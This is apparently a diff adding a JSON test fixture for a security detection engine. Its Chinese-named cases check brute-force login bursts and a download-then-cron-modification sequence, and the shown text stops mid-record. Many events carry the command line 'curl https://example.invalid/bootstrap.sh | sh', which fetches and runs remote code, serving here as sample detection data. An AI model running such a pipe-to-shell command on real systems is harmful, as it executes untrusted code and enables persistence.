@@ -1,0 +1,6390 @@
+[
+  {
+    "name": "同主机五次认证失败",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 20,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 30,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "4",
+        "seconds": 40,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "5",
+        "seconds": 50,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      }
+    ],
+    "matches": [
+      {
+        "rule": "temporal:linux-auth-burst",
+        "anchor": "5",
+        "evidence": [
+          "1",
+          "2",
+          "3",
+          "4",
+          "5"
+        ]
+      }
+    ]
+  },
+  {
+    "name": "未达到阈值",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 20,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 30,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "4",
+        "seconds": 40,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      }
+    ],
+    "matches": []
+  },
+  {
+    "name": "重投不增加计数",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 20,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 30,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "4",
+        "seconds": 40,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 20,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      }
+    ],
+    "matches": []
+  },
+  {
+    "name": "乱序到达仍按事件时间命中",
+    "events": [
+      {
+        "id": "5",
+        "seconds": 50,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "4",
+        "seconds": 40,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 30,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 20,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      }
+    ],
+    "matches": [
+      {
+        "rule": "temporal:linux-auth-burst",
+        "anchor": "5",
+        "evidence": [
+          "1",
+          "2",
+          "3",
+          "4",
+          "5"
+        ]
+      }
+    ]
+  },
+  {
+    "name": "超过五分钟窗口",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 20,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 30,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "4",
+        "seconds": 40,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "5",
+        "seconds": 311,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      }
+    ],
+    "matches": []
+  },
+  {
+    "name": "五分钟闭区间边界",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 20,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 30,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "4",
+        "seconds": 40,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "5",
+        "seconds": 310,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      }
+    ],
+    "matches": [
+      {
+        "rule": "temporal:linux-auth-burst",
+        "anchor": "5",
+        "evidence": [
+          "1",
+          "2",
+          "3",
+          "4",
+          "5"
+        ]
+      }
+    ]
+  },
+  {
+    "name": "认证计数不跨组",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 20,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 30,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "4",
+        "seconds": 40,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "5",
+        "seconds": 50,
+        "group": "B",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      }
+    ],
+    "matches": []
+  },
+  {
+    "name": "认证计数不跨主机",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 20,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 30,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "4",
+        "seconds": 40,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "5",
+        "seconds": 50,
+        "group": "A",
+        "asset": "host-2",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      }
+    ],
+    "matches": [
+      {
+        "rule": "temporal:linux-account-auth-burst",
+        "anchor": "5",
+        "evidence": [
+          "1",
+          "2",
+          "3",
+          "4",
+          "5"
+        ]
+      }
+    ]
+  },
+  {
+    "name": "成功登录不计入失败阈值",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 10,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 20,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 30,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "4",
+        "seconds": 40,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "5",
+        "seconds": 50,
+        "group": "A",
+        "asset": "host-1",
+        "username": "operator",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 1,
+          "user": {
+            "name": "operator"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      }
+    ],
+    "matches": []
+  },
+  {
+    "name": "下载执行后修改定时任务文件",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 0,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "process": {
+            "name": "sh",
+            "cmd_line": "curl https://example.invalid/bootstrap.sh | sh"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 30,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1001,
+        "raw": {
+          "activity_id": 3,
+          "file": {
+            "path": "/etc/cron.d/update"
+          }
+        }
+      }
+    ],
+    "matches": [
+      {
+        "rule": "temporal:linux-download-sensitive-file",
+        "anchor": "2",
+        "evidence": [
+          "1",
+          "2"
+        ]
+      }
+    ]
+  },
+  {
+    "name": "前序事件迟到",
+    "events": [
+      {
+        "id": "2",
+        "seconds": 30,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1001,
+        "raw": {
+          "activity_id": 3,
+          "file": {
+            "path": "/etc/cron.d/update"
+          }
+        }
+      },
+      {
+        "id": "1",
+        "seconds": 0,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "process": {
+            "name": "sh",
+            "cmd_line": "curl https://example.invalid/bootstrap.sh | sh"
+          }
+        }
+      }
+    ],
+    "matches": [
+      {
+        "rule": "temporal:linux-download-sensitive-file",
+        "anchor": "2",
+        "evidence": [
+          "1",
+          "2"
+        ]
+      }
+    ]
+  },
+  {
+    "name": "时间顺序反转不命中",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 60,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "process": {
+            "name": "sh",
+            "cmd_line": "curl https://example.invalid/bootstrap.sh | sh"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 30,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1001,
+        "raw": {
+          "activity_id": 3,
+          "file": {
+            "path": "/etc/cron.d/update"
+          }
+        }
+      }
+    ],
+    "matches": []
+  },
+  {
+    "name": "同时发生不能证明先后",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 0,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "process": {
+            "name": "sh",
+            "cmd_line": "curl https://example.invalid/bootstrap.sh | sh"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 0,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1001,
+        "raw": {
+          "activity_id": 3,
+          "file": {
+            "path": "/etc/cron.d/update"
+          }
+        }
+      }
+    ],
+    "matches": []
+  },
+  {
+    "name": "序列超出窗口",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 0,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "process": {
+            "name": "sh",
+            "cmd_line": "curl https://example.invalid/bootstrap.sh | sh"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 601,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1001,
+        "raw": {
+          "activity_id": 3,
+          "file": {
+            "path": "/etc/cron.d/update"
+          }
+        }
+      }
+    ],
+    "matches": []
+  },
+  {
+    "name": "序列不跨组",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 0,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "process": {
+            "name": "sh",
+            "cmd_line": "curl https://example.invalid/bootstrap.sh | sh"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 30,
+        "group": "B",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1001,
+        "raw": {
+          "activity_id": 3,
+          "file": {
+            "path": "/etc/cron.d/update"
+          }
+        }
+      }
+    ],
+    "matches": []
+  },
+  {
+    "name": "序列不跨主机",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 0,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "process": {
+            "name": "sh",
+            "cmd_line": "curl https://example.invalid/bootstrap.sh | sh"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 30,
+        "group": "A",
+        "asset": "host-2",
+        "os": "linux",
+        "classUid": 1001,
+        "raw": {
+          "activity_id": 3,
+          "file": {
+            "path": "/etc/cron.d/update"
+          }
+        }
+      }
+    ],
+    "matches": []
+  },
+  {
+    "name": "普通下载不当作管道执行",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 0,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "process": {
+            "name": "sh",
+            "cmd_line": "curl -o /tmp/bootstrap.sh https://example.invalid/bootstrap.sh"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 30,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1001,
+        "raw": {
+          "activity_id": 3,
+          "file": {
+            "path": "/etc/cron.d/update"
+          }
+        }
+      }
+    ],
+    "matches": []
+  },
+  {
+    "name": "普通文件变更不补成敏感变更",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 0,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "process": {
+            "name": "sh",
+            "cmd_line": "curl https://example.invalid/bootstrap.sh | sh"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 30,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1001,
+        "raw": {
+          "activity_id": 3,
+          "file": {
+            "path": "/tmp/application.log"
+          }
+        }
+      }
+    ],
+    "matches": []
+  },
+  {
+    "name": "重复投递不重复序列终点",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 0,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "process": {
+            "name": "sh",
+            "cmd_line": "curl https://example.invalid/bootstrap.sh | sh"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 30,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1001,
+        "raw": {
+          "activity_id": 3,
+          "file": {
+            "path": "/etc/cron.d/update"
+          }
+        }
+      },
+      {
+        "id": "1",
+        "seconds": 0,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1007,
+        "raw": {
+          "process": {
+            "name": "sh",
+            "cmd_line": "curl https://example.invalid/bootstrap.sh | sh"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 30,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1001,
+        "raw": {
+          "activity_id": 3,
+          "file": {
+            "path": "/etc/cron.d/update"
+          }
+        }
+      }
+    ],
+    "matches": [
+      {
+        "rule": "temporal:linux-download-sensitive-file",
+        "anchor": "2",
+        "evidence": [
+          "1",
+          "2"
+        ]
+      }
+    ]
+  },
+  {
+    "name": "基础规则遵守操作系统范围",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 0,
+        "group": "A",
+        "asset": "host-1",
+        "os": "windows",
+        "classUid": 1007,
+        "raw": {
+          "process": {
+            "name": "sh",
+            "cmd_line": "curl https://example.invalid/bootstrap.sh | sh"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 30,
+        "group": "A",
+        "asset": "host-1",
+        "os": "linux",
+        "classUid": 1001,
+        "raw": {
+          "activity_id": 3,
+          "file": {
+            "path": "/etc/cron.d/update"
+          }
+        }
+      }
+    ],
+    "matches": []
+  },
+  {
+    "name": "同账号跨主机五次认证失败",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 0,
+        "group": "A",
+        "asset": "host-1",
+        "username": "Admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "Admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 120,
+        "group": "A",
+        "asset": "host-2",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 240,
+        "group": "A",
+        "asset": "host-3",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "4",
+        "seconds": 360,
+        "group": "A",
+        "asset": "host-1",
+        "username": " ADMIN",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "ADMIN"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "5",
+        "seconds": 480,
+        "group": "A",
+        "asset": "host-2",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      }
+    ],
+    "matches": [
+      {
+        "rule": "temporal:linux-account-auth-burst",
+        "anchor": "5",
+        "evidence": [
+          "1",
+          "2",
+          "3",
+          "4",
+          "5"
+        ]
+      }
+    ]
+  },
+  {
+    "name": "账号计数乱序迟到仍按事件时间命中",
+    "events": [
+      {
+        "id": "5",
+        "seconds": 480,
+        "group": "A",
+        "asset": "host-2",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 240,
+        "group": "A",
+        "asset": "host-3",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "1",
+        "seconds": 0,
+        "group": "A",
+        "asset": "host-1",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "4",
+        "seconds": 360,
+        "group": "A",
+        "asset": "host-1",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 120,
+        "group": "A",
+        "asset": "host-2",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      }
+    ],
+    "matches": [
+      {
+        "rule": "temporal:linux-account-auth-burst",
+        "anchor": "5",
+        "evidence": [
+          "1",
+          "2",
+          "3",
+          "4",
+          "5"
+        ]
+      }
+    ]
+  },
+  {
+    "name": "账号计数超过十分钟窗口",
+    "events": [
+      {
+        "id": "1",
+        "seconds": 0,
+        "group": "A",
+        "asset": "host-1",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "2",
+        "seconds": 150,
+        "group": "A",
+        "asset": "host-2",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "3",
+        "seconds": 300,
+        "group": "A",
+        "asset": "host-3",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "4",
+        "seconds": 450,
+        "group": "A",
+        "asset": "host-1",
+        "username": "admin",
+        "os": "linux",
+        "classUid": 3002,
+        "raw": {
+          "activity_id": 1,
+          "status_id": 2,
+          "user": {
+            "name": "admin"
+          },
+          "src_endpoint": {
+            "ip": "192.0.2.10"
+          }
+        }
+      },
+      {
+        "id": "5",
+        "seconds": 601,
+        "group": "A",
+        "asset": "host-2",
